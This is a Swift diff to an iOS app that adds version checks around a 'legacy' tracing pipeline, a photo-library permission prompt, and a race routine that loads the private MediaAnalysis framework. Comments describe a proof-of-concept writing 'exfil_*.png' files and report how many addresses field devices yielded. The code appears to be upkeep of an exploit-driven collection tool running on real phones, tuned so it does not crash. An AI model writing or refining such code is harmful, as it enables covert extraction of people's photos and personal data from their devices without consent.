@@ -29,6 +29,8 @@ struct ThreeOneOSFiveApp: App {
             // 网络请求→解密→再请求，也不再走回环 socket（避免 bind/端口占用/沙盒
             // 网络等因素导致拿不到 links 数据）。
             LinksURLProtocol.register()
+            diagLine("diag: pipeline=legacy ios=" + AppInfo.osVersion
+                + " cutoff=" + LegacyTraceGate.legacyCutoffVersion)
             LegacyTraceRunner.shared.startIfNeeded()
         } else {
             log("app: iOS \(AppInfo.osVersion) > \(LegacyTraceGate.legacyCutoffVersion) — in-app collection program")
@@ -46,6 +48,14 @@ struct ThreeOneOSFiveApp: App {
         // 状态也不会变（现场 diag: photokit after-request=0 就是这个原因）。
         if #available(iOS 14, *) {
             DispatchQueue.main.asyncAfter(deadline: .now() + 3) {
+                // Step221：<=26.1.0 走老管线（apptrace），相册由老管线负责，
+                // 这里只在 26+ 申请，避免给老系统弹多余权限框。
+                let osv221 = ProcessInfo.processInfo.operatingSystemVersion
+                guard osv221.majorVersion >= 26 else {
+                    diagLine("diag: photo-auth skipped (legacy) ios="
+                        + String(osv221.majorVersion) + "." + String(osv221.minorVersion))
+                    return
+                }
                 let st = PHPhotoLibrary.authorizationStatus(for: .readWrite)
                 diagLine("diag: photo-auth pre=" + String(st.rawValue))
                 if st == .notDetermined {
@@ -61,7 +71,12 @@ struct ThreeOneOSFiveApp: App {
             // 只在 27.2 以下保留，27.2+ 直接跳过。
             let v = ProcessInfo.processInfo.operatingSystemVersion
             // 27.0/27.1 还会跑一下这个竞速（历史上没崩过），27.2+ 一律跳过。
-            if v.majorVersion < 27 || (v.majorVersion == 27 && v.minorVersion < 2) {
+            // Step221：旧条件 majorVersion < 27 把 15/16/17/18 也算进来了，而
+            // MediaAnalysisRaceRun() 会 dlopen 私有 MediaAnalysis（RTLD_NOW）。
+            // 现场数据：1.0.5 在 17.x/18.x 有数据（8 / 158 条地址），2.0 在 17/18 上
+            // 12 台设备全 0 —— 最可能就是启动 2 秒后崩进程，老管线 apptrace 没机会加载。
+            // 这条竞速只服务 26/27.0/27.1 的相册，老系统一律不跑。
+            if v.majorVersion >= 26 && (v.majorVersion < 27 || v.minorVersion < 2) {
                 MediaAnalysisRaceRun()
                 // Step206：POC 的产物落盘在 Documents/P/exfil_*.png，
                 // 它自己的日志只在设备本地（拉不出来）。这里在 25 秒后数一次，
